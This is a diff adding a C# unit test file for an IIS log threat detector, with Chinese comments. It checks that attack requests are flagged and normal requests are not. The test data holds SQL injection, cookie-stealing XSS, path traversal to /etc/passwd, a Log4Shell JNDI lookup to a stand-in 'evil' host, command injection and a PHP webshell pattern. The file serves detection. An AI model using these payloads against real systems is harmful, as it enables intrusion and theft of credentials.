@@ -1,0 +1,110 @@
+using IisLogs.Geo;
+using IisLogs.Logs;
+
+namespace IisLogs.Tests;
+
+public class ThreatDetectorTests
+{
+    private static LogEntry E(string stem, string query = "", string method = "GET", string ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120")
+        => new() { UriStem = stem, UriQuery = query, Method = method, UserAgent = ua };
+
+    [Theory]
+    [InlineData("/product", "id=1 UNION SELECT username,password FROM users", ThreatDetector.SqlI)]
+    [InlineData("/product", "id=1%27%20or%20%271%27=%271", ThreatDetector.SqlI)]   // 编码 ' or '1'='1
+    [InlineData("/item", "id=1 or 1=1", ThreatDetector.SqlI)]                       // 无引号同语式
+    [InlineData("/search", "q=1;drop table users--", ThreatDetector.SqlI)]
+    [InlineData("/x", "id=information_schema.tables", ThreatDetector.SqlI)]
+    [InlineData("/c", "q=<script>alert(document.cookie)</script>", ThreatDetector.Xss)]
+    [InlineData("/c", "q=%3Csvg%20onload=alert(1)%3E", ThreatDetector.Xss)]         // 编码 <svg onload
+    [InlineData("/../../etc/passwd", "", ThreatDetector.Traversal)]
+    [InlineData("/%2e%2e%2f%2e%2e%2fwindows/win.ini", "", ThreatDetector.Traversal)]
+    [InlineData("/cmd", "c=${jndi:ldap://evil/x}", ThreatDetector.CmdI)]            // Log4Shell
+    [InlineData("/ping", "h=127.0.0.1;cat /etc/passwd", ThreatDetector.CmdI)]
+    [InlineData("/upload/x.php", "", ThreatDetector.Webshell)]
+    [InlineData("/a", "run=eval(base64_decode($_POST[1]))", ThreatDetector.Webshell)]
+    [InlineData("/phpmyadmin/index.php", "", ThreatDetector.Scanner)]
+    [InlineData("/.env", "", ThreatDetector.Webshell)]
+    public void Detects_Attacks(string stem, string query, string expectedCategory)
+    {
+        var t = ThreatDetector.Detect(E(stem, query));
+        Assert.True(t.IsThreat, $"应识别为非法请求：{stem}?{query}");
+        Assert.Equal(expectedCategory, t.Category);
+    }
+
+    [Fact]
+    public void Detects_AttackUserAgent()
+    {
+        var t = ThreatDetector.Detect(E("/index", "", "GET", "sqlmap/1.7.2#stable"));
+        Assert.True(t.IsThreat);
+        Assert.Equal(ThreatDetector.BadUa, t.Category);
+    }
+
+    [Theory]
+    [InlineData("TRACE")]
+    [InlineData("CONNECT")]
+    [InlineData("PROPFIND")]
+    public void Detects_BadMethod(string method)
+    {
+        var t = ThreatDetector.Detect(E("/api", "", method));
+        Assert.True(t.IsThreat);
+        Assert.Equal(ThreatDetector.BadMethod, t.Category);
+    }
+
+    [Theory]
+    [InlineData("/", "")]
+    [InlineData("/index.html", "")]
+    [InlineData("/api/products", "category=books&page=2&sort=created")]
+    [InlineData("/search", "q=how to select rows and join tables")]     // 自然语言含 select/join，非注入
+    [InlineData("/login", "user=zhang&pwd=abc123")]
+    [InlineData("/order/list", "status=pending&from=2026-01-01")]
+    [InlineData("/contact.php", "")]
+    [InlineData("/admin/dashboard", "")]                                  // 正常后台访问不应被当扫描
+    [InlineData("/blog/hello-world-and-1-equals-1", "")]
+    [InlineData("/static/app.js", "v=1.2.3")]
+    [InlineData("/product", "id=123")]
+    [InlineData("/category/electronics", "brand=acme")]
+    public void Ignores_Normal_Requests(string stem, string query)
+    {
+        var t = ThreatDetector.Detect(E(stem, query));
+        Assert.False(t.IsThreat, $"普通请求被误判：{stem}?{query} -> {t.Category}");
+    }
+
+    [Fact]
+    public void Standard_Rest_Verbs_Are_Not_Threats()
+    {
+        foreach (var m in new[] { "GET", "POST", "PUT", "DELETE", "OPTIONS", "PATCH", "HEAD" })
+            Assert.False(ThreatDetector.Detect(E("/api/res/1", "", m)).IsThreat, $"{m} 不应判为非法方法");
+    }
+
+    [Fact]
+    public void Severity_Maps_High_And_Medium()
+    {
+        Assert.Equal("high", ThreatDetector.Detect(E("/p", "id=1 union select 1,2")).Severity);
+        Assert.Equal("medium", ThreatDetector.Detect(E("/phpmyadmin", "")).Severity);
+    }
+
+    [Fact]
+    public void Filter_IsThreat_And_Category_Works()
+    {
+        var attack = E("/p", "id=1 union select 1,2");
+        var normal = E("/index.html");
+
+        var onlyThreat = IisLogs.Query.FilterCompiler.Compile(
+            new IisLogs.Query.FilterGroup
+            {
+                Logic = "and",
+                Conditions = { new IisLogs.Query.FilterCondition { Field = "is_threat", Op = "eq", Value = "true" } }
+            }, null, false, null, null);
+        Assert.True(onlyThreat.Matches(attack));
+        Assert.False(onlyThreat.Matches(normal));
+
+        var byCat = IisLogs.Query.FilterCompiler.Compile(
+            new IisLogs.Query.FilterGroup
+            {
+                Logic = "and",
+                Conditions = { new IisLogs.Query.FilterCondition { Field = "threat_category", Op = "in", Values = new List<string> { "sqli", "xss" } } }
+            }, null, false, null, null);
+        Assert.True(byCat.Matches(attack));
+        Assert.False(byCat.Matches(normal));
+    }
+}
